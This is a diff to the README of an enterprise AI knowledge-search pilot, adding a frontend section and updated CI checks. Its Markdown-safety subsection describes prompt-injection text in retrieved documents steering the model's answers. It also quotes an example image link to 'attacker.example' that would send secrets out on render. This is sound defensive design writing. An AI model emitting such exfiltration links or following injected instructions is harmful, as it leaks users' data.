@@ -13,7 +13,7 @@ A secure, permission-aware AI operations pilot for enterprise knowledge search, 
 - [x] **Phase 2: Authentication.** Password login, a signed session cookie, and a current-user dependency that carries the role
 - [x] **Phase 3: Ingestion and permission-aware retrieval.** Section-based chunking with exact source offsets, OpenAI embeddings, and vector search with the role filter inside the SQL query
 - [x] **Phase 4: Cited answers.** A `POST /api/chat` endpoint that answers with Claude's structured output, and a backend check of every citation against the retrieved passages
-- [ ] Phase 5: Minimal frontend (first end-to-end workflow)
+- [x] **Phase 5: Minimal frontend.** Sign-in, a chat with cited answers, and a source panel that opens the exact passage. Tagged `v0.1`; see the [demo recording](docs/media/v0.1-demo.webm)
 - [ ] Phase 6: LangGraph orchestration
 - [ ] Phase 7: Analytics through MCP
 - [ ] Phase 8: CRM tickets with human approval
@@ -160,6 +160,38 @@ The tests check that:
 - through `/api/chat`, an analyst never gets a citation from a document restricted to managers, and a manager does;
 - a real chunk with a quote it does not contain, or a claim with a changed figure, is rejected.
 
+## Frontend
+
+The Next.js app has two pages:
+
+- **`/login`.** Email and password sign-in through `POST /api/auth/login`. The backend sets the httpOnly session cookie, so frontend code never sees the token. A visitor who is already signed in goes straight to the chat.
+- **`/` (chat).** Shows the signed-in user and their role, and sends questions to `POST /api/chat`. Each statement in an answer is followed by numbered citations. If the claims are not written word for word in the answer, they are listed under it with their citations instead. Clicking a citation opens the exact source passage beside the chat, with its document, section, file, and character range. "Insufficient evidence" answers and errors are shown in their own style. The backend's error message is shown for 502 and 503.
+
+`proxy.ts` sends visitors without a session cookie from `/` to `/login`. It does not verify the cookie, because only the backend has the signing key. An expired session is caught when `/api/auth/me` or `/api/chat` returns 401, and the user is sent back to `/login`.
+
+Signing out, or an expired session, loads `/login` as a full page instead of a client-side navigation. With Cache Components, Next.js keeps a page's React state when you navigate away, so the previous user's conversation would otherwise still be on screen for the next person who signs in on that browser.
+
+### Rendering Markdown safely
+
+Answers and source passages are rendered as Markdown (headings, lists, bold, tables). Both are untrusted: passages are company documents that may contain prompt-injection text, and an answer can be steered by them. [`components/Markdown.tsx`](frontend/components/Markdown.tsx) therefore:
+
+- never parses raw HTML, so `<script>`, `<iframe>`, and event handlers show as plain text;
+- runs `rehype-sanitize` with an allowlist that has **no images**, because a Markdown image such as `![](https://attacker.example/?q=secret)` would send data out as soon as it renders, without a click;
+- keeps only `http`, `https`, and `mailto` links, and opens them in a new tab with `noopener noreferrer`.
+
+`npm test` checks each of these. With the sanitizer removed, the image test fails.
+
+### API types
+
+The frontend's request and response types are generated from the backend's OpenAPI schema, so they cannot drift from the Pydantic models:
+
+```bash
+cd backend && python -m scripts.export_openapi   # writes frontend/openapi.json
+cd frontend && npm run gen:api                   # writes lib/api-types.ts
+```
+
+Both files are committed. CI regenerates them and fails if either differs, so a backend schema change must ship with the updated types.
+
 ## Sample Data
 
 [`data/documents/`](data/documents/) holds 16 synthetic documents for a fictional company, Corvane Systems, with mixed permissions: 9 for all roles, 4 for managers and admins, and 3 for admins only. Two of them exist to test safety rules: one contains a prompt-injection attempt, and one is restricted but answers a question an analyst might ask. See [`data/README.md`](data/README.md).
@@ -206,6 +238,7 @@ The frontend proxies `/api/*` to the backend, so the browser talks to a single o
 | `python -m scripts.reset_db` | Deletes all data, reruns every migration, and seeds. Refuses to run unless `DATABASE_URL` points at `localhost`. Run `scripts.ingest` afterward to restore the chunks. |
 | `python -m scripts.ingest` | Seeds, then chunks and embeds every document. Only new or changed chunks are embedded. Safe to run repeatedly. |
 | `alembic upgrade head` | Applies new migrations. |
+| `python -m scripts.export_openapi` | Writes the API schema to `frontend/openapi.json`. Run `npm run gen:api` in `frontend/` afterward. Needs no database. |
 
 ### Checks
 
@@ -214,7 +247,7 @@ These are the same checks CI runs on every push and pull request:
 ```bash
 cd backend && ruff check . && ruff format --check . && pytest       # needs the database running
 cd mcp_server && ruff check . && ruff format --check . && pytest
-cd frontend && npm run lint && npm run typecheck
+cd frontend && npm run lint && npm run gen:api && npm run typecheck && npm test
 ```
 
 ## Project Structure
